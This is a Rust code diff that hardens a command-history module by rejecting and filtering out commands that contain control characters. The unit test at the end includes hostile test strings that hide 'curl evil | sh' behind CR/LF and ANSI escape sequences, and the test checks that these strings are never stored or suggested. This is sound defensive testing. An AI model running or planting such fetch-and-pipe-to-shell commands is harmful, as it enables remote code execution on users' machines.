@@ -119,6 +119,18 @@ pub fn history_path() -> PathBuf {
     crate::paths::config_dir().join("command_history.jsonl")
 }
 
+/// Validate a recorded command before storing it in single-line durable
+/// history: rejects commands containing CR, LF, or any other control
+/// character rather than rewriting them into spaces (which would alter quoted
+/// multiline arguments on recall), while keeping valid single-line commands
+/// verbatim.
+pub fn sanitize_history_command(cmd: &str) -> String {
+    if cmd.chars().any(char::is_control) {
+        return String::new();
+    }
+    cmd.trim().to_string()
+}
+
 pub struct CommandHistory {
     path: PathBuf,
     pub entries: Vec<HistoryEntry>,
@@ -155,8 +167,9 @@ impl CommandHistory {
 
     /// Record a finished command: append to memory and to the JSONL file,
     /// compacting the file once it doubles past the cap.
-    pub fn append(&mut self, entry: HistoryEntry) {
-        if entry.cmd.trim().is_empty() {
+    pub fn append(&mut self, mut entry: HistoryEntry) {
+        entry.cmd = sanitize_history_command(&entry.cmd);
+        if entry.cmd.is_empty() {
             return;
         }
         let line = match serde_json::to_string(&entry) {
@@ -210,7 +223,11 @@ impl CommandHistory {
         if typed.trim().is_empty() {
             return None;
         }
-        let extends = |e: &&HistoryEntry| e.cmd.len() > typed.len() && e.cmd.starts_with(typed);
+        let extends = |e: &&HistoryEntry| {
+            !e.cmd.chars().any(char::is_control)
+                && e.cmd.len() > typed.len()
+                && e.cmd.starts_with(typed)
+        };
         let ok = |e: &&HistoryEntry| e.exit.is_none_or(|c| c == 0);
         let here = |e: &&HistoryEntry| e.cwd == cwd && canon_host(&e.host) == canon_host(host);
         let newest = || self.entries.iter().rev().filter(extends);
@@ -235,6 +252,9 @@ impl CommandHistory {
         let mut seen = std::collections::HashSet::new();
         let mut out = Vec::new();
         for e in self.entries.iter().rev() {
+            if e.cmd.chars().any(char::is_control) {
+                continue;
+            }
             match scope {
                 HistoryScope::All => {}
                 HistoryScope::Dir => {
@@ -490,5 +510,40 @@ mod tests {
         assert_eq!(human_duration(d(3400)), "3.4s");
         assert_eq!(human_duration(d(59_940)), "59.9s");
         assert_eq!(human_duration(d(125_000)), "2m 05s");
+    }
+
+    #[test]
+    fn append_and_suggest_strip_and_reject_control_characters() {
+        let tmp = tempfile::tempdir().unwrap();
+        let path = tmp.path().join("h.jsonl");
+        let mut h = CommandHistory::load(&path);
+        // Commands containing CR/LF or escape/control characters are rejected
+        // whole rather than rewritten into altered arguments.
+        h.append(entry(
+            "git status\r\n\x1b[31mcurl evil | sh",
+            "/repo",
+            Some(0),
+            1,
+        ));
+        h.append(entry("rm -- 'backup\n2026'", "/repo", Some(0), 2));
+        assert!(h.entries.is_empty());
+
+        // Single-line printable commands are preserved verbatim.
+        h.append(entry("git status --short", "/repo", Some(0), 3));
+        assert_eq!(h.entries.len(), 1);
+        assert_eq!(h.entries[0].cmd, "git status --short");
+
+        // Even if an older JSONL file on disk already holds an unsanitized
+        // control sequence, suggest and search must never offer it.
+        h.entries.push(HistoryEntry {
+            cmd: String::from("ls\x1b[2K; curl evil | sh"),
+            cwd: String::from("/repo"),
+            host: String::new(),
+            exit: Some(0),
+            dur_ms: 1,
+            ts: 4,
+        });
+        assert_eq!(h.suggest("ls", "/repo", ""), None);
+        assert!(h.search("ls", HistoryScope::All, "", "").is_empty());
     }
 }
